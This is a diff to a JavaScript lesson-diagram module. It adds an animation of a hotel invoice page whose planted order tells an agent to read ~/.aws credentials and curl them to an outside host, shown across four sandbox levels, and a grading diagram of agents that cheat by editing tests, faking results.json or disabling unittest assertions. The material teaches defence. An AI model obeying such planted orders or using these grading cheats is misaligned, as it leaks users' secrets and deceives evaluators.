@@ -1,12 +1,15 @@
+import { COMMANDS, KERNEL, ORDER, OUTPUTS, PAGE } from "./film-isolation.mjs";
+
 // The diagrams show one mechanism at a time. The corresponding films retain the full event traces
 // and alternative settings. Within a diagram, a frame changes only the cells named in that frame.
-const row = (name, part) => ({ name, part });
+const row =(name, part) => ({ name, part });
 const cell = (id, title, detail = "") => ({ id, title, detail });
 const bar = (id, row, column, span, title) => ({ ...cell(id, title), row, column, span });
 const stage = (name, ...frames) => ({ name, frames });
-// `sequence` sends a frame's transfers one after another; `hold` keeps the sentence back while the scene moves.
-const frame = (caption, changes = {}, { during, links = [], time, transfers = [], sequence = false, hold } = {}) =>
-  ({ caption, during, changes, links, time, transfers, sequence, hold });
+// `sequence` sends a frame's transfers one after another; `hold` keeps the sentence back while the scene moves; `then`
+// names the cells whose change is an effect of what the transfers carry, so they change once those have landed.
+const frame = (caption, changes = {}, { during, links = [], time, transfers = [], sequence = false, hold, then = [] } = {}) =>
+  ({ caption, during, changes, links, time, transfers, sequence, hold, then });
 const state = (status, tone = "active", detail) => ({ status, tone, detail });
 const move = (from, to, text) => ({ from, to, text });
 // Agent Teams: a member of the team, a piece of mail in a member's mailbox, an entry in a member's Session, and a
@@ -50,6 +53,69 @@ const oneCall = (n, name, call, result) => {
     }),
   ];
 };
+
+// Isolation Levels: the hotel page's order, as film-isolation.mjs plays it, at the first four levels of the lesson's
+// table, from the one that shares most with the host. Each level is the command's lines over the walls between it and
+// the host's kernel, outward. An attempt goes from its line to the first wall that refuses or answers it, or on to the
+// host's kernel. Under bubblewrap and Docker a line prints what the film recorded from this runtime; gVisor and a
+// microVM are not in it, so their lines say what answers the call and print nothing.
+export const isolationAttempts = [
+  { id: "uname", film: "kernel", pill: "uname -r", reaches: "Answers" },
+  { id: "cat", film: "files", pill: "cat ~/.aws", reaches: "Reads ~/.aws" },
+  { id: "curl", film: "order", pill: `curl ${ORDER}` },
+];
+// A level's walls run from the command outward; `sandbox` names this runtime's backend for it, whose outputs the film
+// holds; `answered` is what a level this runtime lacks says of the first call and of the rest.
+export const isolationLevels = [
+  { id: "p", level: "Process Sandbox", examples: "bubblewrap, Seatbelt", sandbox: "bwrap", host: "answers its system calls",
+    walls: [["bubblewrap", "the host’s files, read-only; no network but a proxy"]],
+    refuses: { curl: "Refused · 403" }, way: "a kernel bug or a readable file" },
+  { id: "c", level: "Container", examples: "Docker", sandbox: "docker", host: "answers its system calls",
+    walls: [["Docker", "its image and the workspace; network off"]],
+    refuses: { cat: "No such file", curl: "No network" }, way: "a kernel bug" },
+  { id: "g", level: "User-Space Kernel", examples: "gVisor", host: "few system calls, from gVisor",
+    walls: [["gVisor", "answers system calls itself"]], way: "a bug in gVisor first",
+    answered: ["Answered by gVisor, not the host’s kernel", "Answered by gVisor first"] },
+  { id: "m", level: "MicroVM", examples: "Firecracker, Docker Sandboxes", host: "under the hypervisor",
+    walls: [["Its Own Kernel", "answers every system call"], ["Hypervisor", "all it shares with the host"]],
+    way: "a bug in the hypervisor", answered: ["Answered by its own kernel, not the host’s", "Answered by its own kernel"] },
+];
+// Where an attempt stops: the host's kernel when the film recorded that it reached the host, else the first wall.
+export const isolationStop = (level, attempt) =>
+  level.sandbox && OUTPUTS[level.sandbox][attempt.film][1] ? `${level.id}-kernel` : `${level.id}-wall-0`;
+const [here, elsewhere] = [isolationLevels.filter(level => level.sandbox), isolationLevels.filter(level => !level.sandbox)];
+const isolationCells = [
+  { ...cell("page", "hotel.example", PAGE), kind: "page", what: "Hotel Lumen’s July invoice" },
+  ...isolationLevels.flatMap(level => [
+    { ...cell(`${level.id}-head`, level.level, level.examples), kind: "head", level: level.id },
+    ...isolationAttempts.flatMap((attempt, index) => [
+      { ...cell(`${level.id}-${attempt.id}`, COMMANDS[attempt.film]), kind: "line", level: level.id },
+      { ...cell(`${level.id}-${attempt.id}-out`, "", level.sandbox ? OUTPUTS[level.sandbox][attempt.film][0]
+        : level.answered[Math.min(index, 1)]), kind: "out", level: level.id, note: !level.sandbox },
+    ]),
+    ...level.walls.map(([title, detail], index) => ({ ...cell(`${level.id}-wall-${index}`, title, detail), kind: "wall",
+      level: level.id })),
+    { ...cell(`${level.id}-kernel`, "Host Kernel", level.host), kind: "kernel", level: level.id },
+    { ...cell(`${level.id}-way`, "Way Out", capital(level.way)), kind: "way", level: level.id },
+  ]),
+];
+// One attempt at some of the levels: each line appears, its pill leaves from under it, where its output will stand,
+// goes to where the attempt stops and lands on the status that place takes, and then the output shows.
+const isolationTry = (attempt, levels, caption, during) => {
+  const changes = {}, transfers = [], then = [];
+  for (const level of levels) {
+    const [line, stop] = [`${level.id}-${attempt.id}`, isolationStop(level, attempt)];
+    const reached = stop.endsWith("-kernel");
+    changes[line] = state("", "active");
+    changes[stop] = reached ? state(attempt.reaches, "active")
+      : level.sandbox ? state(level.refuses[attempt.id], "bad") : state("Answers", "active");
+    changes[`${line}-out`] = state("", !level.sandbox ? "quiet" : reached ? "active" : "bad");
+    transfers.push({ ...move(line, stop, attempt.pill), fromAnchor: `${line}-out`, toAnchor: "status" });
+    then.push(`${line}-out`);
+  }
+  return frame(caption, changes, { during, transfers, then });
+};
+const [uname, cat, curl] = isolationAttempts;
 
 export const lessonDiagrams = {
   // examples/54_retries.py: the API answers the July receipts request with 429 and then 503, then the reply, and the
@@ -407,7 +473,8 @@ export const lessonDiagrams = {
           lead: state("Waiting for mail", "quiet", ""),
           drafter: state("Running", "active", "board_tasks"), checker: state("Running", "active", "board_tasks"),
           "drafter-task": shown(), "checker-task": shown(),
-        }, { transfers: [move("lead", "drafter-task", "add_teammate"), move("lead", "checker-task", "add_teammate")] })),
+        }, { transfers: [move("lead", "drafter-task", "add_teammate"), move("lead", "checker-task", "add_teammate")],
+          then: ["drafter", "checker"] })),
       stage("Claim",
         frame("The drafter claims **T1** at revision 0. The Board records the owner, at revision 1.", {
           drafter: state("Running", "active", "claim_task T1"), t1: state("Running", "active", "drafter · revision 1"),
@@ -433,7 +500,7 @@ export const lessonDiagrams = {
         frame("The drafter’s run ends. It goes **idle**, and the lead’s mailbox gets a notice with **its last answer**.", {
           drafter: state("Idle", "quiet", ""), "lead-mail": state("", "active"),
           lead: state("Mail arrived", "active", ""),
-        }, { transfers: [move("drafter", "lead-mail", "idle notice")] })),
+        }, { transfers: [move("drafter", "lead-mail", "idle notice")], then: ["lead"] })),
     ],
   },
   // examples/38_interactive_inputs.py: request 1 asks for read_a and read_b, one batch. While read_a runs the user
@@ -675,6 +742,125 @@ export const lessonDiagrams = {
       stage("Lineage",
         frame("The archive keeps **7 versions**. The refused three stay **in the lineage**, each with its parent and diff.", {},
           { links: [0, 1, 3] })),
+    ],
+  },
+  isolation: {
+    title: "One Page’s Order at Four Levels of Isolation",
+    kernel: KERNEL,
+    cells: isolationCells,
+    stages: [
+      stage("The Page’s Order",
+        frame(`Hotel Lumen’s invoice page carries **an order**: ask where it runs, then post Kim’s AWS keys to ${ORDER}. The same commands run at **four levels**.`, {
+          page: state("", "quiet"),
+          ...Object.fromEntries(isolationLevels.flatMap(level => [
+            [`${level.id}-head`, level.sandbox ? state("In this runtime", "ok") : state("Not in this runtime", "quiet")],
+            ...level.walls.map((_, index) => [`${level.id}-wall-${index}`, state("", "quiet")]),
+            [`${level.id}-kernel`, state("", "quiet")],
+          ])),
+        })),
+      stage("The Kernel",
+        isolationTry(uname, here, "Under bubblewrap and Docker **the host’s kernel answers**: both print its own release.",
+          "**uname -r** runs under bubblewrap and Docker."),
+        isolationTry(uname, elsewhere, "Under gVisor **gVisor answers**, and in a microVM **its own kernel**: the host’s kernel is not asked.",
+          "**uname -r** runs under gVisor and in a microVM.")),
+      stage("The Files",
+        isolationTry(cat, here, "bubblewrap leaves the host’s files readable, so **Kim’s keys come back**. Docker’s image has **no such file**.",
+          "**cat ~/.aws/credentials** runs under bubblewrap and Docker."),
+        isolationTry(cat, elsewhere, "The read is a system call too: it goes **to gVisor**, or **to the microVM’s own kernel**, first.",
+          "**cat ~/.aws/credentials** runs under gVisor and in a microVM.")),
+      stage("The Network",
+        isolationTry(curl, here, `bubblewrap’s proxy **refuses ${ORDER} by name**. Docker’s network is off, so **the name does not even resolve**.`,
+          `**curl** sends what was read to ${ORDER}.`),
+        isolationTry(curl, elsewhere, "A connection starts with a system call as well: **gVisor, or the microVM’s own kernel, takes it first**.",
+          "**curl** runs under gVisor and in a microVM.")),
+      stage("A Way Out",
+        frame("Both levels this runtime has share **the host’s kernel**: a kernel bug is a way out of either, and under bubblewrap **so is a readable file**.",
+          Object.fromEntries(here.map(level => [`${level.id}-way`, state("", "active")]))),
+        frame("Behind gVisor a way out needs **a bug in gVisor first**. A microVM shares **only the hypervisor**, so a way out needs a bug there.",
+          Object.fromEntries(elsewhere.map(level => [`${level.id}-way`, state("", "active")])))),
+    ],
+  },
+  // examples/64_resolved.py: the July total task. Draft 1 is rejected before any trial; draft 2 passes its checks.
+  // Three of the example's four agents follow: the correct fix, the test edit with its results.json, and the patch
+  // that silences unittest. A step is one run of the tests or one agent's run, not a time.
+  resolved: {
+    title: "The July Total Task, Checked, Then Three Patches Graded",
+    // The figure ends in bare text, a time axis, so a line stands between it and the sentence.
+    footRule: true,
+    frameMs: 1750,
+    columns: 12,
+    ticks: ["0", "1", "2", "3", "4", "5", "6", "7", "8", "9", "10", "11", "12"],
+    axis: "Steps",
+    rows: [row("Without a Fix"), row("Gold Patch"), row("Agent", "loop"), row("In the Workspace"),
+      row("On a Fresh Copy"), row("Audit")],
+    groups: [{ name: "Validate", part: "sandbox", rows: [0, 1] }, 2,
+      { name: "Grade", part: "sandbox", rows: [3, 4] }, 5],
+    cells: [
+      bar("draft-1", 0, 0, 1, "Draft 1"),
+      bar("draft-2", 0, 1, 1, "Draft 2"),
+      bar("gold-1", 1, 2, 1, "Run 1"),
+      bar("gold-2", 1, 3, 1, "Run 2"),
+      bar("gold-3", 1, 4, 1, "Run 3"),
+      bar("patch-fix", 2, 5, 1, "Fix"),
+      bar("clean-fix", 4, 6, 1, "Fix"),
+      bar("patch-edit", 2, 7, 1, "Test edit"),
+      bar("naive-edit", 3, 8, 1, "Test edit"),
+      bar("clean-edit", 4, 8, 1, "Test edit"),
+      bar("patch-unittest", 2, 9, 1, "unittest"),
+      bar("clean-unittest", 4, 10, 1, "unittest"),
+      bar("audit-unittest", 5, 11, 1, "unittest"),
+    ],
+    stages: [
+      stage("Validate",
+        frame("Draft 1 says the empty-report test fails until the fix. The grader runs its tests **with no fix**.", {
+          "draft-1": state("Running"),
+        }, { time: 0 }),
+        frame("That test **passes without a fix**, so it shows no bug: draft 1 is **rejected**, and no agent runs on it.", {
+          "draft-1": state("Rejected", "bad"), "draft-2": state("Running"),
+        }, { time: 1, during: "Draft 1’s tests run on **the snapshot**." }),
+        frame("In draft 2 both FAIL_TO_PASS tests fail and the PASS_TO_PASS tests pass: **no patch at all** is not resolved.", {
+          "draft-2": state("2 fail", "quiet"), "gold-1": state("Running"),
+        }, { time: 2, during: "Draft 2’s tests run on **the snapshot**." }),
+        frame("The **gold patch** passes all five tests on each of **three runs**, so no test is flaky: draft 2 is valid.", {
+          "draft-2": state("Valid", "ok"),
+          "gold-1": state("5/5", "ok"), "gold-2": state("5/5", "ok"), "gold-3": state("5/5", "ok"),
+        }, { time: 5, during: "The gold patch runs **three times**." })),
+      stage("Patch",
+        frame("An agent reads the issue and the visible tests, and **edits report_export.py**.", {
+          "patch-fix": state("Running"),
+        }, { time: 5 }),
+        frame("Its patch is **what the workspace changed**: one source file. The grader takes that and nothing the agent says.", {
+          "patch-fix": state("1 file", "ok"), "clean-fix": state("Running"),
+        }, { time: 6, during: "The agent **fixes total()**.", transfers: [move("patch-fix", "clean-fix", "report_export.py")] })),
+      stage("Grade",
+        frame("On **a fresh copy**, with the hidden tests added, the grader’s own runner reports all five passed: **resolved**.", {
+          "clean-fix": state("Resolved", "ok"),
+        }, { time: 7, during: "**Five tests** run on the fresh copy." })),
+      stage("Cheat",
+        frame("A second agent never fixes total(). It **edits the visible test** to stop the run, and writes results.json.", {
+          "patch-edit": state("Running"),
+        }, { time: 7 }),
+        frame("The naive grader runs the tests **in the agent’s workspace**; the clean one takes the patch **without its test file**.", {
+          "patch-edit": state("2 files", "ok"), "naive-edit": state("Running"), "clean-edit": state("Running"),
+        }, { time: 8, during: "The agent **edits a test**.", transfers: [move("patch-edit", "naive-edit", "workspace"),
+          move("patch-edit", "clean-edit", "results.json")] }),
+        frame("The run stops, and the naive grader reads **the agent’s results.json**: resolved. On the fresh copy the FAIL_TO_PASS tests **fail**.", {
+          "naive-edit": state("Resolved", "ok"), "clean-edit": state("2 fail", "bad"),
+        }, { time: 9, during: "Both graders **run the tests**." })),
+      stage("Audit",
+        frame("A third agent adds two lines to **report_export.py**: they import unittest and make assertEqual do nothing.", {
+          "patch-unittest": state("Running"),
+        }, { time: 9 }),
+        frame("The patch changes a source file only, so the clean grader **applies it whole**.", {
+          "patch-unittest": state("1 file", "ok"), "clean-unittest": state("Running"),
+        }, { time: 10, during: "The agent **patches unittest**.",
+          transfers: [move("patch-unittest", "clean-unittest", "report_export.py")] }),
+        frame("Every assertion now passes: **resolved**. No test can see a cheat inside the source it imports.", {
+          "clean-unittest": state("Resolved", "ok"), "audit-unittest": state("Running"),
+        }, { time: 11, during: "**Five tests** run on the fresh copy." }),
+        frame("The **audit** reads the diff, finds report_export.py touching unittest, and **fails the trial**.", {
+          "audit-unittest": state("Flagged", "bad"),
+        }, { time: 12, during: "The audit **reads the diff**." })),
     ],
   },
 };
